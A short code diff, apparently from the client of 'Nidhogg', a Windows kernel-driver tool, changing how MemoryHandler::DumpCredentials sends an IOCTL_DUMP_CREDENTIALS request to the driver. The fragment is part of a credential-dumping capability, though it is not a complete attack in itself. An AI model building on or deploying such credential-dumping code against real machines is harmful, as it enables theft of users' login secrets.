@@ -402,11 +402,12 @@ CredentialsInformation MemoryHandler::DumpCredentials() {
 	}
 
 	// Getting credentials size.
+	IoctlCredentialsSizeRequest sizeRequest{ credentialsSize, credSize.CredentialsCount };
 	if (!NidhoggDeviceControl(*hNidhogg.get(),
 		IOCTL_DUMP_CREDENTIALS,
-		&credentialsSize, 
-		sizeof(IoctlCredentialsSize), 
-		&credentialsSize, 
+		&sizeRequest,
+		sizeof(sizeRequest),
+		&sizeRequest,
 		sizeof(IoctlCredentialsSize),
 		&returned, 
 		nullptr)) {
